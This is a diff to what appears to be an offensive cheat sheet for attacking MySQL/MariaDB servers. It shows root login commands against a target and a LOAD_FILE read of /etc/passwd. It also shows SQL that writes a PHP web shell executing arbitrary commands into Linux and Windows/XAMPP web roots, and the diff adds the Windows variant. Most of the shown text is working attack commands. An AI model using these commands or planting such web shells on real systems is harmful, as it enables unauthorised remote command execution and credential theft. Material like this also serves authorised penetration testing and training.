@@ -71,7 +71,7 @@ MariaDB is a MySQL fork on the same port and wire protocol, so the `mysql` clien
 mysql -h TARGET -u root -p                 # prompts for the password
 mysql -h TARGET -u root -pPassword123      # inline — note there is NO space after -p
 mariadb -h TARGET -u root -p               # MariaDB's own client, same flags
-mysql -h TARGET -u root -p --skip-ssl      # if the TLS handshake is refused
+mysql -h TARGET -u root -p --skip-ssl      # (or --ssl=FALSE) if the TLS handshake is refused
 ```
 
 Orient yourself, list the schema, then pull the account hashes:
@@ -90,7 +90,8 @@ Read a local file and write a web shell into the document root (needs the `FILE`
 ```sql
 SHOW VARIABLES LIKE 'secure_file_priv';    -- ''=anywhere, NULL=disabled, a path=only under there
 SELECT LOAD_FILE('/etc/passwd');
-SELECT '<?php system($_GET["c"]); ?>' INTO OUTFILE '/var/www/html/s.php';
+SELECT '<?php system($_GET["c"]); ?>' INTO OUTFILE '/var/www/html/s.php';       -- Linux web root
+SELECT '<?php system($_GET["c"]); ?>' INTO OUTFILE 'C:\\xampp\\htdocs\\s.php';  -- Windows/XAMPP (escape the backslashes)
 ```
 
 Client quirks worth knowing:
